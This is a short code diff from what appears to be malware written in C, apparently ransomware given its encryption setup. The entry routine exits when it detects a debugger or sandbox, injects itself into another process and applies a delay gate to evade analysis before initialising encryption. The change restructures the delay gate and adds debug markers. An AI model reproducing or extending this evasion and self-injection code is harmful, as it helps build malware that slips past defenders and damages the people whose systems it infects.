@@ -905,7 +905,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
     }
     if (!_is_forced() && !_is_injected() && (_anti_debug() || _sandbox())) ExitProcess(0); _mk("ANALYSIS");
     { int nn = 0; LPWSTR* nv = CommandLineToArgvW(GetCommandLineW(), &nn); BOOL ni = nv && argz_option(nn, nv, L"noinj"); if (!ni && !_is_injected() && _inject_self()) ExitProcess(0); _mk("INJ"); }
-    if (!_is_injected()) _delay_gate(); _mk("DELAY");
+    { int q1 = _is_injected(); if (q1) _mk("INJD"); else { _mk("GATE"); _delay_gate(); _mk("DELAYED"); } } _mk("DELAY");
     ECRYPT_init(); _mk("ECRYPT");
     _mem_initialize();
 
